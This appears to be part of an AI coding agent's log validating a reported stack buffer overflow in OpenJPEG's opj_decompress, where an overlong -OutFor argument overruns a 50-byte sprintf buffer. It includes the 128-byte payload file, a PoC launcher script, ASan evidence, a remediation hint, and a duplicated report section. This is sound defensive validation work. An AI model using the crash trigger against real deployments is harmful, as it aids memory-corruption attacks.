+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: Not applicable; the vulnerable parser is executable-contained CLI code.
++- Related library: Not applicable
++- Related library API/entrypoint: Not applicable
++- Harness design rationale: Not applicable
++- Harness evidence role: Not applicable
+ 
+ ## Workspace
+ 
+@@ -40,7 +40,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: Source checkout `/home/kery-qi/yf/openjpeg` and sanitizer build `/home/kery-qi/yf/openjpeg/build/bin`.
+ 
+ ## Case
+ 
+@@ -48,32 +48,34 @@
+ - File: src/bin/jp2/opj_decompress.c
+ - Function: parse_cmdline_decoder
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 5 provided only file, function, id, and type.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs/run_outfor_overflow.sh`; payload `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt` (SHA-256 `63af390d9b5d360782708d94d00f7832ee0b296e0988340fdce06b7e8a6b6024`).
++- Command: `python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh`
++- Executed target command: `/home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005
++- Environment: `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`; `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`; `MSAN_OPTIONS=halt_on_error=1:symbolize=1`; `TSAN_OPTIONS=halt_on_error=1`; `LSAN_OPTIONS=detect_leaks=0`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stderr.txt` and `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stderr.txt`
++- Exit code: `-6` in the ASan-confirming runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 130`; `outformat` is shown as `[464, 514)` with the access at offset `514`, overflowing that variable.
++- Relevant stack/source frames: `vsprintf`; `sprintf`; `parse_cmdline_decoder /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:699:13`; `main /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:1365:9`
++- Source link: `src/bin/jp2/opj_decompress.c:697-699` declares `char outformat[50]`, assigns `of = opj_optarg`, then calls `sprintf(outformat, ".%s", of)` without bounding the argument length.
+ 
+ ## Reasoning
+ 
+-pending
++The case is confirmed. `parse_cmdline_decoder` handles the executable option `-OutFor` by formatting the user-controlled option argument into a fixed 50-byte stack buffer with `sprintf`. The PoC supplies 128 `A` characters as the option value. ASan reports a 130-byte stack write in `sprintf`, with the stack trace pointing directly to `parse_cmdline_decoder` at line 699 and the frame layout identifying `outformat` as the overflowed object. The same sanitizer finding was captured in repeated executable runs, satisfying the executable validation constraint.
+ 
+ ## Limitations
+ 
+-pending
++The first attempted run used `--OutFor`, but this project accepts single-hyphen long options and rejected that spelling before reaching the vulnerable branch. The confirming evidence uses the documented `-OutFor` syntax. No custom harness was used. The repository was dirty at initialization because generated build and validation-output files were present.
+ 
+ ## Remediation Hint
+ 
+-pending
++Replace the unbounded `sprintf(outformat, ".%s", of)` with a bounded copy/format operation that checks `strlen(of) + 2 <= sizeof(outformat)` before writing, and reject overly long `-OutFor` values with a clear parse error.
+
+codex
+Verdict: `confirmed`.
+
+ASan reproducibly reports a `stack-buffer-overflow` in `parse_cmdline_decoder` via the sanitizer-built `opj_decompress` executable using `-OutFor` with an oversized argument. Validation mode: `executable-poc`.
+
+Reports written:
+- [reports/case.md](/home/kery-qi/yf/openjpeg/row-validation-output/case-005/reports/case.md)
+- [summary.zh.md](/home/kery-qi/yf/openjpeg/row-validation-output/case-005/summary.zh.md)
+
+Final gate passed with `--require-zh-report`. Orchestrator result path: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/result.json`.
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+diff --git a/row-validation-output/case-005/reports/case.md b/row-validation-output/case-005/reports/case.md
+index ab2617b039571d2c1c9a490feab93fb9b0a152a4..4114494276e81b052ecc6377dfdecef8043a3860
+--- a/row-validation-output/case-005/reports/case.md
++++ b/row-validation-output/case-005/reports/case.md
+@@ -2,9 +2,9 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow in `parse_cmdline_decoder`.
++- Reason: The sanitizer-built `opj_decompress` executable reproducibly reports a stack write past the fixed 50-byte `outformat` buffer when `-OutFor` receives a 128-byte argument.
+ 
+ ## Target
+ 
+@@ -13,23 +13,23 @@
+ - Worktree dirty at init: True
+ - Binary: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+ - Binary SHA-256: 80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c
+-- Sanitizer family: 
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `src/bin/jp2/opj_decompress.c` is compiled directly into the `opj_decompress` CLI target; confirmation must come from running that sanitizer-built executable.
++- Confirming target: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
++- Auxiliary harness used: No
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: Not applicable; the vulnerable parser is executable-contained CLI code.
++- Related library: Not applicable
++- Related library API/entrypoint: Not applicable
++- Harness design rationale: Not applicable
++- Harness evidence role: Not applicable
+ 
+ ## Workspace
+ 
+@@ -40,7 +40,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: Source checkout `/home/kery-qi/yf/openjpeg` and sanitizer build `/home/kery-qi/yf/openjpeg/build/bin`.
+ 
+ ## Case
+ 
+@@ -48,32 +48,34 @@
+ - File: src/bin/jp2/opj_decompress.c
+ - Function: parse_cmdline_decoder
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 5 provided only file, function, id, and type.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs/run_outfor_overflow.sh`; payload `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt` (SHA-256 `63af390d9b5d360782708d94d00f7832ee0b296e0988340fdce06b7e8a6b6024`).
++- Command: `python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh`
++- Executed target command: `/home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005
++- Environment: `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`; `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`; `MSAN_OPTIONS=halt_on_error=1:symbolize=1`; `TSAN_OPTIONS=halt_on_error=1`; `LSAN_OPTIONS=detect_leaks=0`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stderr.txt` and `/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stderr.txt`
++- Exit code: `-6` in the ASan-confirming runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 130`; `outformat` is shown as `[464, 514)` with the access at offset `514`, overflowing that variable.
++- Relevant stack/source frames: `vsprintf`; `sprintf`; `parse_cmdline_decoder /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:699:13`; `main /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:1365:9`
++- Source link: `src/bin/jp2/opj_decompress.c:697-699` declares `char outformat[50]`, assigns `of = opj_optarg`, then calls `sprintf(outformat, ".%s", of)` without bounding the argument length.
+ 
+ ## Reasoning
+ 
+-pending
++The case is confirmed. `parse_cmdline_decoder` handles the executable option `-OutFor` by formatting the user-controlled option argument into a fixed 50-byte stack buffer with `sprintf`. The PoC supplies 128 `A` characters as the option value. ASan reports a 130-byte stack write in `sprintf`, with the stack trace pointing directly to `parse_cmdline_decoder` at line 699 and the frame layout identifying `outformat` as the overflowed object. The same sanitizer finding was captured in repeated executable runs, satisfying the executable validation constraint.
+ 
+ ## Limitations
+ 
+-pending
++The first attempted run used `--OutFor`, but this project accepts single-hyphen long options and rejected that spelling before reaching the vulnerable branch. The confirming evidence uses the documented `-OutFor` syntax. No custom harness was used. The repository was dirty at initialization because generated build and validation-output files were present.
+ 
+ ## Remediation Hint
+ 
+-pending
++Replace the unbounded `sprintf(outformat, ".%s", of)` with a bounded copy/format operation that checks `strlen(of) + 2 <= sizeof(outformat)` before writing, and reject overly long `-OutFor` values with a clear parse error.
+
+tokens used
+51,301
